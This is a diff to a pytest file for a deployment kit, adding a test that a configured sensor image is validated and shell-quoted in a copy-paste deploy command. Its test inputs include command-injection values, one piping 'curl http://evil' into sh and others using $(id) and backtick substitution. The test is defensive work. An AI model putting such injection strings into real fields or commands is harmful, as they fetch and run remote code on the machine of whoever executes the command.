@@ -1,5 +1,6 @@
 """Deployment kit and trip test."""
 import json
+import shlex
 import tomllib
 
 import pytest
@@ -66,6 +67,19 @@ def test_manager_url_falls_back_to_the_request_and_image_is_configurable(tenants
     body = deploy(tenants.users["admin_a"]).json()
     assert tomllib.loads(body["files"]["sensor.toml"])["manager"] == "http://testserver"
     assert " registry.example/df:1 --config " in body["command"]
+
+
+@pytest.mark.parametrize("image", ["ghcr.io/x/y:1; curl http://evil|sh", "x/y:$(id)", "x/y `id`", "X/Y", "a" * 300])
+def test_the_sensor_image_is_an_image_reference_and_is_quoted(tenants, monkeypatch, image):
+    """API-615: kits put the image in a copy-paste shell command."""
+    from deceptionfield import config
+    with pytest.raises(ValueError, match="image reference"):
+        config.save("boss", "sensor_image", image)
+    for good in ("ghcr.io/owner/name:0.2.4-rc.2", "localhost:5000/df", "df@sha256:" + "a" * 64, ""):
+        config.save("boss", "sensor_image", good)
+    monkeypatch.setitem(settings.CONFIG, "sensor_image", image)  # A host value is not checked: it is quoted.
+    command = deploy(tenants.users["admin_a"]).json()["command"]
+    assert f" {shlex.quote(image)} --config " in command and shlex.split(command)[9] == image
 
 
 @pytest.mark.parametrize("url,loopback", [
